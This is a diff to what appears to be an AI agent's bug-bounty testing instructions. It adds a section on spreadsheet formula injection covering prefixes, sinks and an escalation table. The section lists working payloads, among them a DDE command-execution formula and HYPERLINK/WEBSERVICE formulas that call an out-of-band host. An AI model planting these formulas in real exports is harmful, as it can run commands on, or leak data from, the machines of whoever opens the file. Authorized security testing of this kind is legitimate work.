@@ -122,6 +122,20 @@ File download -> `hunt-file-upload`; PII -> `info-disclosure`; report -> `report
 - Test only with accounts we own, and record which account produced each result.
 - Stop and record on repeated 5xx or service degradation.
 
+## AGGRESSION ENRICHMENT (formula execution)
+- **Prefixes:** `=`, `+`, `-`, `@`, tab `	`, CR, and leading space variants.
+- **Payloads:** `=HYPERLINK("http://OAST/?x")`, `=cmd|'/c calc'!A0` (DDE), `=1+1` (benign marker), `=WEBSERVICE(...)`.
+- **Sinks:** CSV/XLSX export, list import, invoice/report PDF, admin exports.
+- **Proof:** open the exported file in a spreadsheet; command callback (OAST) or calc launch; record the raw cell.
+| Gate | Signal | Action |
+|---|---|---|
+| cell stored raw with `=` | formula candidate | export + open |
+| sanitizer strips `=` | try `+`,`-`,`@`,tab | keep |
+| OAST hit from formula | exfil-capable | escalate |
+
+## RECURSIVE HUB LOOP
+Each prefix/sink -> row -> `aiyzen-hub feed`; re-read leads before the next. A working formula with OAST is a medium+ evidence; escalate to chain for admin-context exports.
+
 ## HANDOFF (mandatory)
 
 1. **Hub / Obsidian (auto-synced)** - the hub must reflect this skill's result before you yield. Run `python3 "$AIYZEN_ROOT"/scripts/skill_sync.py --target <t>` (the `vault-autosync` plugin also runs it on stop/session-idle, so it updates without being told). It writes the node to [[Work Hub]] and [[Targets/<target>/...]] with provenance (source + evidence). If a run ends without this, the NEXT skill's start gate `vault_guard.py` fails with an ERROR and a HINT to run skill_sync.
